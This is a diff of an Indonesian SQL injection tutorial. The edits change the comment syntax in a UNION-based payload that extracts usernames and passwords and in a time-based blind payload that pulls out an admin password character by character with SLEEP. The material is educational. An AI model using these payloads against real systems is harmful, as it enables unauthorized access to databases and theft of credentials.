@@ -123,13 +123,13 @@ Nah, union ini bisa kita manfaatkan untuk melakukan eksploitasi SQL Injection de
 Berdasarkan kode program yang rentan sebelumnya, kita bisa melakukan pencarian pada table users dengan cara membuat payload seperti ini:
 
 ```sql
-chocolate chip" union select username, password, null from users--
+chocolate chip" union select username, password, null from users-- -
 ```
 
-kenapa kita perlu menambahkan ``--`` pada akhir query, karena kita perlu melakukan commenting sehingga petik 2 di akhir query orisinil dan segala query di belakangnya tidak diikutkan dalam eksekusi perintah SQL. Kira-kira berikut merupakan hasil akhir query dari payload SQL Injection yang kita buat:
+kenapa kita perlu menambahkan ``-- -`` pada akhir query, karena kita perlu melakukan commenting sehingga petik 2 di akhir query orisinil dan segala query di belakangnya tidak diikutkan dalam eksekusi perintah SQL. Kira-kira berikut merupakan hasil akhir query dari payload SQL Injection yang kita buat:
 
 ```sql
-SELECT * FROM cookies WHERE flavor = "chocolate chip" union select username, password, null from users-- "
+SELECT * FROM cookies WHERE flavor = "chocolate chip" union select username, password, null from users-- -"
 ```
 
 Dengan payload tersebut, kita bisa mendapatkan konten dari tables users.
@@ -174,7 +174,7 @@ if __name__ == '__main__':
 
 Kita bisa melakukan crafting payload sepertit berikut untuk mengeksfiltrasi data pada table lain:
 ```SQL
-chocolate chip" AND IF(SUBSTRING((SELECT password from users WHERE user='admin'),1,1)='a',SLEEP(5),0)--
+chocolate chip" AND IF(SUBSTRING((SELECT password from users WHERE user='admin'),1,1)='a',SLEEP(5),0)-- - 
 ```
 Kita breakdown satu-satu:
 1. (cond) AND (cond); Command ini berfungsi untuk melakukan operasi boolean yang akan return true apa bila kondisi sebelah kanan dan kirinya adalah tidak false
@@ -184,7 +184,7 @@ Kita breakdown satu-satu:
 
 Kira-kira berikut hasil query akhirnya:
 ```SQL
-SELECT * FROM products WHERE id=984 AND IF(SUBSTRING((SELECT password from users WHERE user='admin'),1,1)='a',SLEEP(5),0)
+SELECT * FROM cookies WHERE flavour="chocolate chips" AND IF(SUBSTRING((SELECT password from users WHERE user='admin'),1,1)='a',SLEEP(5),0)-- -
 ```
 
 Apabila hasil dari eksfiltrasi data itu valid, maka query akan disleep selama beberapa detik sebelum selesai. Lakukan teknik ini berungkali untuk setiap lengthnya sehingga kalian bisa mendapatkan semua data yang ada.
